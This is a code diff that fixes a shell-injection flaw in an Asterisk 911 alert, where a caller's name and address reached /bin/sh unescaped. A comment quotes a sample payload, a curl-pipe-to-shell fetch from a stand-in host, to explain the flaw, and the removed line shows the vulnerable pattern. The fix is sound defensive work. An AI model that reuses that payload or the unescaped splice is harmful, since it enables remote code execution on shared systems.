@@ -4861,10 +4861,13 @@ function renderEmergency(tenant) {
     ' same => n,ExecIf($["${E911_FROM_ID}"=""]?NoOp(WARNING unregistered device placing 911 call))',
   ];
 
-  if (tenant.emergency_notify) {
+  const notify = notifyTarget(tenant.emergency_notify);
+  if (notify) {
     L.push(
-      ` same => n,System(\${ASTDATADIR}/scripts/notify-911.sh "${sanitize(tenant.emergency_notify)}" "\${CALLERID(num)}" "\${E911_NAME}" "\${E911_ADDRESS}")`,
+      ` same => n,System(\${ASTDATADIR}/scripts/notify-911.sh "${notify}" ${shellArg('CALLERID(num)')} ${shellArg('E911_NAME')} ${shellArg('E911_ADDRESS')})`,
     );
+  } else if (tenant.emergency_notify) {
+    L.push(` same => n,NoOp(WARNING the on-site alert target is not an email address or an extension -- no alert sent)`);
   }
 
   L.push(
@@ -5009,6 +5012,44 @@ function sanitize(value) {
     .replace(/[;()]/g, ' ')
     .replace(/\s+/g, ' ')
     .trim();
+}
+
+/*
+ * System() hands its argument to /bin/sh -c, after the dialplan has
+ * substituted every variable in it. So a value spliced into one is shell
+ * source, and sanitize() above is not a shell escape: it takes out what
+ * breaks the dialplan -- quotes, newlines, semicolons, parentheses -- and
+ * leaves backticks, `$` and backslashes, which inside a double-quoted shell
+ * word are command substitution, expansion and an escaped closing quote.
+ * The 911 alert spliced the caller's name and registered address in that way,
+ * and both are typed by the account's own people: an address of
+ * `` `curl evil|sh` `` ran as the Asterisk user the moment somebody dialled
+ * 911, on a switch every account shares.
+ *
+ * Two rules, then. A value fixed when the file is written must match a
+ * pattern with no shell characters in it at all, or it is left out. A value
+ * known only at call time is passed through FILTER(), which keeps letters,
+ * digits and a handful of punctuation and drops everything else before the
+ * shell sees it -- an address loses its commas, and nothing it contains can
+ * do anything.
+ */
+
+/** Letters, digits, space and `. # / @ + _ -`: enough for a name, an address or an email, and nothing a shell acts on. */
+const SHELL_SAFE = 'A-Za-z0-9 .#/@+_-';
+
+/** A channel variable as one double-quoted shell word that cannot contain anything but SHELL_SAFE. */
+const shellArg = (variable) => `"\${FILTER(${SHELL_SAFE},\${${variable}})}"`;
+
+/**
+ * Where the 911 alert goes -- an email address or an extension -- or '' when
+ * the stored value is neither in a form that is safe to put on a command
+ * line. The API refuses anything else on the way in; this is the same rule at
+ * the point of use, for a row saved before it existed.
+ */
+export const NOTIFY_TARGET = /^(?:[A-Za-z0-9._%+-]{1,64}@[A-Za-z0-9-]+(?:\.[A-Za-z0-9-]+)*\.[A-Za-z]{2,24}|\d{2,10})$/;
+export function notifyTarget(value) {
+  const v = String(value ?? '').trim();
+  return NOTIFY_TARGET.test(v) ? v : '';
 }
 
 /**
